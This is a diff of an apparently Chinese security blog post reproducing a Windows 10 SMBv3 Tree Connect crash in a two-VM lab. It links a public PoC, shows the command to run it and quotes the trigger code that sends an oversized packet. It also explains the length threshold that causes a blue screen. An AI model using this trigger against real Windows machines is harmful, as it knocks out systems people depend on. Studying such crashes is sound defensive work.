@@ -118,42 +118,39 @@
 <p>链接：<a href="http://paper.seebug.org/215/?utm_source=tuicool&amp;utm_medium=referral">漏洞分析</a></p>
 <p><strong><em>漏洞复现</em></strong></p>
 <p>环境：</p>
-<div class="highlight"><pre><span></span>两台虚拟机网络同属于 vmnet9
+<div class="highlight"><pre><span></span><code>两台虚拟机网络同属于 vmnet9
 虚拟机1：archlinux 192.168.1.1
 虚拟机2：Win10 x64 192.168.1.2
-</pre></div>
-
+</code></pre></div>
 
 <p>首先将 linux 模拟成一台 SMB 服务器，下载该漏洞的 POC</p>
 <p><a href="https://github.com/lgandx/PoC/tree/master/SMBv3%20Tree%20Connect">Github地址</a></p>
 <p>将下载下来的 Win10.py 和 odict.py 两个文件同时存在放 Linux 系统中。这里之所以不使用  windows 系统是因为 windows 系统默认监听了 445 端口，这种情况下 poc 会产生一个 socket 错误，手动关闭 445 端口的监听是个办法，但不如直接使用 Linux 系统方便。</p>
 <p>运行脚本后，Linux 这台虚拟机便被模拟成一台 SMB 服务器。</p>
-<div class="highlight"><pre><span></span>python2 Win10.py
-</pre></div>
-
+<div class="highlight"><pre><span></span><code>python2 Win10.py
+</code></pre></div>
 
 <p>使用 Win10 访问 SMB 服务器</p>
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/win10smbv3/win10unc.png" alt="win10unc" /></div>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/win10smbv3/win10unc.png" alt="win10unc" /></div>
 
 <p>触发漏洞，Win10 蓝屏崩溃</p>
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/win10smbv3/win10die.png" alt="win10die" /></div>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/win10smbv3/win10die.png" alt="win10die" /></div>
 
 <p>此时模拟的 SMB 服务器状态</p>
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/win10smbv3/win10py.png" alt="win10py" /></div>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/win10smbv3/win10py.png" alt="win10py" /></div>
 
 <p><strong><em>POC分析</em></strong></p>
 <p>Win10.py 文件 408 到 416 行代码如下</p>
-<div class="highlight"><pre><span></span>## Tree Connect
-if data[16:18] == &quot;\x03\x00&quot;:
-    head = SMBv2Header(Cmd=&quot;\x03\x00&quot;, MessageId=GrabMessageID(data), PID=&quot;\xff\xfe\x00\x00&quot;, TID=&quot;\x01\x00\x00\x00&quot;, CreditCharge=GrabCreditCharged(data), Credits=GrabCreditRequested(data), NTStatus=&quot;\x00\x00\x00\x00&quot;, SessionID=GrabSessionID(data))
-    t = SMB2TreeData(Data=&quot;C&quot;*1500)#//BUG &lt;============这里控制数据长度
-    packet1 = str(head)+str(t)
-    buffer1 = longueur(packet1)+packet1
-    print &quot;[*]Triggering Bug; Tree Connect SMBv2 packet sent.&quot;
-    self.request.send(buffer1)
-    data = self.request.recv(1024)
-</pre></div>
-
+<div class="highlight"><pre><span></span><code><span class="err">##</span><span class="w"> </span><span class="nt">Tree</span><span class="w"> </span><span class="nt">Connect</span>
+<span class="nt">if</span><span class="w"> </span><span class="nt">data</span><span class="cp">[</span><span class="mi">16</span><span class="p">:</span><span class="mi">18</span><span class="cp">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="s2">&quot;\x03\x00&quot;</span><span class="o">:</span>
+<span class="w">    </span><span class="nt">head</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nt">SMBv2Header</span><span class="o">(</span><span class="nt">Cmd</span><span class="o">=</span><span class="s2">&quot;\x03\x00&quot;</span><span class="o">,</span><span class="w"> </span><span class="nt">MessageId</span><span class="o">=</span><span class="nt">GrabMessageID</span><span class="o">(</span><span class="nt">data</span><span class="o">),</span><span class="w"> </span><span class="nt">PID</span><span class="o">=</span><span class="s2">&quot;\xff\xfe\x00\x00&quot;</span><span class="o">,</span><span class="w"> </span><span class="nt">TID</span><span class="o">=</span><span class="s2">&quot;\x01\x00\x00\x00&quot;</span><span class="o">,</span><span class="w"> </span><span class="nt">CreditCharge</span><span class="o">=</span><span class="nt">GrabCreditCharged</span><span class="o">(</span><span class="nt">data</span><span class="o">),</span><span class="w"> </span><span class="nt">Credits</span><span class="o">=</span><span class="nt">GrabCreditRequested</span><span class="o">(</span><span class="nt">data</span><span class="o">),</span><span class="w"> </span><span class="nt">NTStatus</span><span class="o">=</span><span class="s2">&quot;\x00\x00\x00\x00&quot;</span><span class="o">,</span><span class="w"> </span><span class="nt">SessionID</span><span class="o">=</span><span class="nt">GrabSessionID</span><span class="o">(</span><span class="nt">data</span><span class="o">))</span>
+<span class="w">    </span><span class="nt">t</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nt">SMB2TreeData</span><span class="o">(</span><span class="nt">Data</span><span class="o">=</span><span class="s2">&quot;C&quot;</span><span class="o">*</span><span class="nt">1500</span><span class="o">)</span><span class="err">#</span><span class="o">//</span><span class="nt">BUG</span><span class="w"> </span><span class="o">&lt;============</span><span class="nt">这里控制数据长度</span>
+<span class="w">    </span><span class="nt">packet1</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nt">str</span><span class="o">(</span><span class="nt">head</span><span class="o">)+</span><span class="nt">str</span><span class="o">(</span><span class="nt">t</span><span class="o">)</span>
+<span class="w">    </span><span class="nt">buffer1</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nt">longueur</span><span class="o">(</span><span class="nt">packet1</span><span class="o">)+</span><span class="nt">packet1</span>
+<span class="w">    </span><span class="nt">print</span><span class="w"> </span><span class="s2">&quot;</span><span class="cp">[</span><span class="o">*</span><span class="cp">]</span><span class="s2">Triggering Bug; Tree Connect SMBv2 packet sent.&quot;</span>
+<span class="w">    </span><span class="nt">self</span><span class="p">.</span><span class="nc">request</span><span class="p">.</span><span class="nc">send</span><span class="o">(</span><span class="nt">buffer1</span><span class="o">)</span>
+<span class="w">    </span><span class="nt">data</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nt">self</span><span class="p">.</span><span class="nc">request</span><span class="p">.</span><span class="nc">recv</span><span class="o">(</span><span class="nt">1024</span><span class="o">)</span>
+</code></pre></div>
 
 <p>其中 t = SMB2TreeData(Data="C"*1500) 是关键点，源码中发送了 1500 个 “C” ，head 长度为 80，所以packet1 总长度为 1580。经过测试，只要数据包超过 0x400(即十进制的1024) 便会触发漏洞，减去 head 长度，data 长度只要大于 945 便会引发蓝屏。</p>
 <p><strong><em>总结</em></strong></p>
